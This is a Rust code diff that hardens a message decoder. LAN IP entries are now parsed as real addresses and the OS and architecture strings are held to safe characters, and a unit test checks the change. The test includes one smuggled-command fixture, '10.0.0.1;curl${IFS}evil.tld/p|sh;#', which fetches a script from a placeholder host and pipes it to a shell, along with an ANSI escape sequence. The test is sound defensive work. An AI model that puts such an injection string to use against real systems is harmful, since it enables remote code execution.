@@ -791,12 +791,17 @@ impl Message {
                     let mut ips = Vec::with_capacity(cnt);
                     for _ in 0..cnt {
                         let ip = read_str_u16(&mut src)?;
-                        if ip.len() <= 64 && ip.is_ascii() && !ip.bytes().any(|b| b <= 0x20 || b == 0x7f) {
-                            ips.push(ip);
+                        if let Ok(parsed) = ip.parse::<std::net::IpAddr>() {
+                            ips.push(parsed.to_string());
                         }
                     }
-                    let os_clean = if os.len() <= 64 { os } else { String::new() };
-                    let arch_clean = if arch.len() <= 64 { arch } else { String::new() };
+                    let is_safe_ident = |s: &str| {
+                        s.len() <= 32
+                            && s.bytes()
+                                .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'-' | b'_' | b'.'))
+                    };
+                    let os_clean = if is_safe_ident(&os) { os } else { String::new() };
+                    let arch_clean = if is_safe_ident(&arch) { arch } else { String::new() };
                     (os_clean, arch_clean, ips)
                 };
                 Self::MyInfo {
@@ -1683,6 +1688,34 @@ mod tests {
                 os: String::new(),
                 arch: String::new(),
                 lan_ips: Vec::new(),
+            }
+        );
+    }
+
+    #[test]
+    fn my_info_rejects_shell_injection_in_lan_ips_and_control_chars_in_os_arch() {
+        let mut raw = BytesMut::new();
+        put_str_u16(&mut raw, "a1b2c3d4e5").unwrap();
+        put_str_u64(&mut raw, "root");
+        put_str_u64(&mut raw, "box");
+        put_str_u64(&mut raw, "");
+        put_str_u16(&mut raw, "linux\x1b[31m").unwrap();
+        put_str_u16(&mut raw, "amd64").unwrap();
+        raw.put_u16(3);
+        put_str_u16(&mut raw, "10.0.0.1;curl${IFS}evil.tld/p|sh;#").unwrap();
+        put_str_u16(&mut raw, "192.168.10.5").unwrap();
+        put_str_u16(&mut raw, "fd00:0000::0001").unwrap();
+        let decoded = Message::decode_payload(msg_type::MY_INFO, &raw).unwrap();
+        assert_eq!(
+            decoded,
+            Message::MyInfo {
+                uuid: "a1b2c3d4e5".into(),
+                username: "root".into(),
+                hostname: "box".into(),
+                memo: String::new(),
+                os: String::new(),
+                arch: "amd64".into(),
+                lan_ips: vec!["192.168.10.5".into(), "fd00::1".into()],
             }
         );
     }
